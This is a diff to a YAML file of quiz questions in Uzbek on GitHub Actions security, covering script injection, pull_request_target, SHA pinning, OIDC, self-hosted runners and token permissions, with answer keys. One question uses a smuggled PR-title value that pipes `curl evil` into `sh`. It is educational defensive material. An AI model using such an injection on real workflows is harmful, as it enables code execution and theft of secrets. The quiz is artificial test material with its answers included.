@@ -18,50 +18,50 @@ sources:
 quiz:
   - q: "Workflow `run: echo \"title=${{ github.event.pull_request.title }}\"` qatoriga ega. PR sarlavhasi `x\"; curl evil | sh; echo \"` bo'lsa nima bo'ladi?"
     options:
-      - "Sarlavha skript matniga qo'yiladi, shell uni buyruq sifatida o'qiydi va qo'shimcha buyruq bajariladi"
-      - "Hech narsa: GitHub ifodani avtomatik qochiradi (escape)"
-      - "Workflow ishga tushmaydi, chunki sarlavhada qo'shtirnoq bor"
-      - "Faqat sarlavha logda ko'rinmaydi"
+      - "Sarlavha skript matniga qo'yiladi va shell uni buyruq sifatida bajarib yuboradi"
+      - "Hech narsa: GitHub `${{ }}` ichidagi qiymatni shell uchun o'zi avtomatik qochiradi"
+      - "Workflow ishga tushmaydi: sarlavhadagi qo'shtirnoq YAML sintaksisini buzadi"
+      - "Sarlavha oddiy matn sifatida chiqadi, chunki `echo` argumenti bajarilmaydi"
     answer: 0
-    explain: "Ifoda skript yaratilishidan oldin matn sifatida o'rniga qo'yiladi, shuning uchun qo'shtirnoq va nuqta-vergul shell sintaksisiga aylanadi. Tuzatish: qiymatni env orqali berish, skript matni esa o'zgarmas qoladi."
+    explain: "Ifoda skript yaratilishidan oldin matn sifatida o'rniga qo'yiladi, shuning uchun qo'shtirnoq va nuqta-vergul shell sintaksisiga aylanadi va qo'shimcha buyruq bajariladi. Tuzatish: qiymatni env orqali berish, skript matni esa o'zgarmas qoladi."
   - q: "`pull_request_target` bilan ishga tushadigan workflow `actions/checkout` ga PR'ning head SHA'sini beradi va keyin `npm test` ishga tushiradi. Asosiy xavf qaysi?"
     options:
-      - "Test sekin ishlaydi"
-      - "Fork'dan kelgan notanish kod imtiyozli kontekstda (repo yozuv huquqi va sirlar bilan) bajariladi"
-      - "Checkout noto'g'ri branch'ni oladi"
-      - "npm test hech qachon ishlamaydi"
+      - "Testlar sekin ishlaydi va runner navbati uzoq vaqt band bo'lib qoladi"
+      - "Fork'dan kelgan notanish kod sirlar va repo yozuv huquqi bilan bajariladi"
+      - "Checkout noto'g'ri branch'ni oladi va test asosiy kodni tekshiradi"
+      - "`npm test` ishlamaydi: bu trigger'da fork kodi bajarilishi taqiqlangan"
     answer: 1
     explain: "Bu trigger imtiyozli: asosiy branch kontekstida ishlaydi va sirlarga kira oladi. Ishonchsiz PR kodini checkout qilib bajarish hujumchiga shu imtiyozlarni beradi."
   - q: "Jamoa action'larni `@v4` tegi bilan chaqiradi. Nima uchun to'liq commit SHA'ga qotirish kuchliroq?"
     options:
-      - "SHA qisqaroq yoziladi"
-      - "SHA action'ni tezroq yuklaydi"
-      - "Teg ishlamaydi, faqat SHA ishlaydi"
-      - "Teg ko'chirilishi yoki o'chirilishi mumkin, commit SHA esa o'zgarmas obyektni bildiradi"
+      - "SHA qisqaroq yoziladi va shu sabab workflow review'i ancha osonlashadi"
+      - "SHA bilan action keshdan tezroq yuklanib, vaqt tejaladi"
+      - "Teg bilan chaqirilgan action sandbox'siz ishga tushadi"
+      - "Teg ko'chirilishi mumkin, to'liq commit SHA esa o'zgarmaydi"
     answer: 3
     explain: "Repoga kirish olgan hujumchi tegni zararli commit'ga ko'chira oladi. SHA'ni soxtalashtirish SHA-1 kolliziyasini talab qiladi. Qotirish yangilanishni qo'lda boshqarishni talab qiladi: trade-off."
   - q: "CI uchun uzoq muddatli bulut access key'i repository secret sifatida saqlanadi. Qaysi variant xavfni eng ko'p kamaytiradi?"
     options:
-      - "Key'ni ko'proq belgidan iborat qilish"
-      - "Key'ni har yili almashtirish"
-      - "OIDC federation: job har safar qisqa muddatli credential oladi, statik key bo'lmaydi"
-      - "Key'ni workflow faylida emas, wiki'da saqlash"
+      - "Key'ni uzunroq va murakkabroq qilib, taxmin qilib topishni qiyinlashtirish"
+      - "Key'ni har yili bir marta qo'lda yangisiga almashtirib turishni joriy qilish"
+      - "OIDC federation: statik key o'rniga har bir job qisqa muddatli credential oladi"
+      - "Key'ni repository secret o'rniga jamoaning yopiq wiki sahifasida saqlash"
     answer: 2
     explain: "Statik key chiqib ketsa, u muddatsiz ishlaydi. OIDC bilan credential job'ga xos va qisqa umrli; qo'shimcha: federation huquqi sirga kirish huquqidan ajratiladi."
   - q: "Public repozitoriyda self-hosted runner ishlatilmoqda. Nima uchun bu xavfli?"
     options:
-      - "Runner doim sekin"
-      - "Har kim PR ochib, runner'ni doimiy ravishda buzadigan kodni ishga tushirishi mumkin, chunki runner tozalangan VM kafolati bermaydi"
-      - "Public repo uchun runner o'rnatib bo'lmaydi"
-      - "Runner faqat private repo bilan ishlaydi"
+      - "Self-hosted runner'lar kuchsizroq: build sekinlashib, xavfsizlik testlari tushadi"
+      - "Begona PR kodi toza VM kafolati yo'q mashinada ishlab, unda iz qoldira oladi"
+      - "Public repo'ga runner ulab bo'lmaydi, shuning uchun sozlama xato ishlaydi"
+      - "Runner repo sirlarini barcha tashrif buyuruvchilarga ochiq ko'rsatib qo'yadi"
     answer: 1
-    explain: "GitHub-hosted runner har job uchun toza efemer VM; self-hosted runner bunday kafolatga ega emas va bitta job keyingisiga ta'sir qilishi mumkin (masalan, buyruq qatoridagi sirlar ps orqali ko'rinadi)."
+    explain: "GitHub-hosted runner har job uchun toza efemer VM; self-hosted runner bunday kafolatga ega emas, shuning uchun PR orqali kelgan kod uni doimiy buzishi va keyingi job'larga ta'sir qilishi mumkin (masalan, buyruq qatoridagi sirlar ps orqali ko'rinadi)."
   - q: "Pipeline'dagi `permissions` bloki yo'q va repozitoriy default token huquqi keng. Qaysi qoida yaxshiroq?"
     options:
-      - "Default huquqni faqat o'qish, kerak bo'lgan job'ga alohida yozuv huquqi berish"
-      - "Hamma job'larga yozuv huquqi berish, chunki xato kamayadi"
-      - "Token'ni o'chirib tashlash"
-      - "Huquqni foydalanuvchi tanlasin"
+      - "Default huquqni faqat o'qish qilib, yozuvni kerakli job'ga alohida berish"
+      - "Hamma job'larga yozuv huquqi berish, shunda huquq xatolari kamayadi"
+      - "Token huquqini keng qoldirib, sirlarni logda maskalashga tayanish"
+      - "Huquq darajasini PR ochgan foydalanuvchiga tanlash imkonini berish"
     answer: 0
     explain: "Least privilege: GITHUB_TOKEN uchun default minimal (contents: read), kerak joyda job darajasida oshiriladi. Shunda bitta buzilgan qadam hamma narsaga yozolmaydi."
 task:
